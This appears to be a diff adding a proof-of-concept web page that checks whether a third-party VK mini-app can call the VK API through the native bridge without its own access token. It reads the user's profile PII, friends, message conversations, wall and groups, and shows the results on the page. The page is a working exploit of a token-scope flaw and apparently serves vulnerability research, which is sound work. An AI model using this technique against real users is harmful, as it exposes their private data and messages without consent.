@@ -1,0 +1,136 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>VK Bridge Scope PoC (read-only)</title>
+<style>
+  :root { color-scheme: dark; }
+  body { margin:0; font-family:-apple-system,Roboto,Segoe UI,sans-serif; background:#0f1115; color:#e6e9ef; padding:16px; }
+  h1 { font-size:18px; margin:0 0 4px; }
+  .sub { font-size:12px; color:#8b93a7; margin:0 0 12px; line-height:1.4; }
+  .banner { background:#14301c; border:1px solid #1f6f3a; color:#7ee2a3; font-size:12px; padding:8px 10px; border-radius:8px; margin-bottom:12px; }
+  table { width:100%; border-collapse:collapse; font-size:12px; }
+  th,td { text-align:left; padding:6px 8px; border-bottom:1px solid #222733; vertical-align:top; }
+  th { color:#8b93a7; font-weight:600; }
+  .ok { color:#7ee2a3; font-weight:700; }
+  .err { color:#ff8a8a; font-weight:700; }
+  .wait { color:#d8c56a; }
+  td.data { font-family:ui-monospace,Menlo,Consolas,monospace; color:#cbd3e6; word-break:break-all; max-width:0; }
+  #log { margin-top:14px; font-family:ui-monospace,Menlo,Consolas,monospace; font-size:10px; white-space:pre-wrap; color:#5f6777; max-height:180px; overflow:auto; border-top:1px solid #222733; padding-top:8px; }
+  .k { color:#9db2ff; }
+</style>
+</head>
+<body>
+  <h1>VK Bridge Scope PoC</h1>
+  <p class="sub">Authorized research. Страница вызывает VK API через <span class="k">VKWebAppCallAPIMethod</span> БЕЗ передачи access_token и отображает ответ <b>здесь же</b>. Назначение — проверить, какой scope имеет токен, который нативный слой подставляет third-party mini-app'у.</p>
+  <div class="banner">READ-ONLY. Никакие данные не отправляются на сторонний сервер. Ни одно действие не изменяет аккаунт (нет write/send/post/изменения настроек).</div>
+  <div id="meta" class="sub"></div>
+  <table>
+    <thead><tr><th>VK API метод</th><th style="width:64px">Статус</th><th>Ответ сервера (что получил third-party апп)</th></tr></thead>
+    <tbody id="rows"></tbody>
+  </table>
+  <div id="log"></div>
+
+<script src="https://unpkg.com/@vkontakte/vk-bridge/dist/browser.min.js"></script>
+<script>
+(function(){
+  var V = "5.199";
+  // READ-ONLY methods only. Each proves a distinct token scope.
+  var METHODS = [
+    { m:"account.getProfileInfo", p:{},                                   why:"ФИО, телефон, bdate — PII" },
+    { m:"account.getInfo",        p:{fields:"country,lang,2fa_required"}, why:"настройки аккаунта" },
+    { m:"users.get",              p:{fields:"photo_200,bdate,city"},      why:"профиль (self)" },
+    { m:"friends.get",            p:{count:5},                            why:"scope: friends" },
+    { m:"messages.getConversations", p:{count:1},                         why:"scope: messages (!)" },
+    { m:"wall.get",               p:{count:1},                            why:"scope: wall" },
+    { m:"groups.get",             p:{count:5, extended:0},                why:"scope: groups" }
+  ];
+
+  var rowsEl = document.getElementById("rows");
+  var logEl  = document.getElementById("log");
+  var metaEl = document.getElementById("meta");
+  var index  = {};
+
+  function log(s){ logEl.textContent += s + "\n"; logEl.scrollTop = logEl.scrollHeight; }
+  function trunc(s, n){ s = String(s); return s.length > n ? s.slice(0,n) + " …(+"+(s.length-n)+")" : s; }
+
+  METHODS.forEach(function(x){
+    var tr = document.createElement("tr");
+    tr.innerHTML = '<td>'+x.m+'<div class="sub" style="margin:0">'+x.why+'</div></td>'+
+                   '<td id="st_'+x.m+'" class="wait">…</td>'+
+                   '<td class="data" id="dt_'+x.m+'"></td>';
+    rowsEl.appendChild(tr);
+    index["poc_"+x.m] = x.m;
+  });
+
+  function setResult(method, ok, payload){
+    var st = document.getElementById("st_"+method);
+    var dt = document.getElementById("dt_"+method);
+    if(!st) return;
+    st.textContent = ok ? "OK" : "ERR";
+    st.className = ok ? "ok" : "err";
+    dt.textContent = trunc(typeof payload === "string" ? payload : JSON.stringify(payload), 600);
+  }
+
+  var bridge = window.vkBridge;
+  metaEl.textContent = "UA: " + navigator.userAgent;
+
+  // Receive side: vk-bridge knows the Android receive plumbing; we catch every event.
+  if (bridge && bridge.subscribe){
+    bridge.subscribe(function(e){
+      var ev = (e && e.detail) ? e.detail : e;
+      if(!ev || !ev.type) return;
+      log("EVENT " + ev.type + " " + trunc(JSON.stringify(ev.data||{}), 160));
+      var rid = ev.data && ev.data.request_id;
+      if (ev.type === "VKWebAppCallAPIMethodResult" && rid && index[rid]){
+        setResult(index[rid], true, ev.data.response);
+      } else if (ev.type === "VKWebAppCallAPIMethodFailed" && rid && index[rid]){
+        setResult(index[rid], false, ev.data);
+      }
+    });
+  } else {
+    log("vk-bridge lib NOT loaded — falling back to pure raw AndroidBridge (no receive correlation).");
+  }
+
+  function sendRaw(method, params, rid){
+    // Faithful to the finding: call the native JS interface directly, NO access_token supplied.
+    var body = JSON.stringify({ method: method, params: params, request_id: rid });
+    try {
+      if (window.AndroidBridge && window.AndroidBridge.VKWebAppCallAPIMethod){
+        window.AndroidBridge.VKWebAppCallAPIMethod(body);
+        log("SENT(raw AndroidBridge) " + method);
+        return true;
+      }
+    } catch(err){ log("raw send error " + method + ": " + err); }
+    return false;
+  }
+
+  function sendViaLib(x, rid){
+    // Fallback / cross-check: use the official SDK (also omits access_token).
+    var params = Object.assign({ v:V }, x.p);
+    bridge.send("VKWebAppCallAPIMethod", { method:x.m, params:params, request_id:rid })
+      .then(function(r){ setResult(x.m, true, r.response); })
+      .catch(function(err){ setResult(x.m, false, err); });
+  }
+
+  function fire(){
+    try { bridge && bridge.send && bridge.send("VKWebAppInit", {}); } catch(e){}
+    var i = 0;
+    (function next(){
+      if (i >= METHODS.length) return;
+      var x = METHODS[i++];
+      var rid = "poc_" + x.m;
+      var params = Object.assign({ v:V }, x.p);
+      var sentRaw = sendRaw(x.m, params, rid);
+      if (!sentRaw && bridge && bridge.send) sendViaLib(x, rid);
+      setTimeout(next, 700); // sequential, gentle
+    })();
+  }
+
+  // give the bridge a moment to attach
+  setTimeout(fire, 600);
+})();
+</script>
+</body>
+</html>
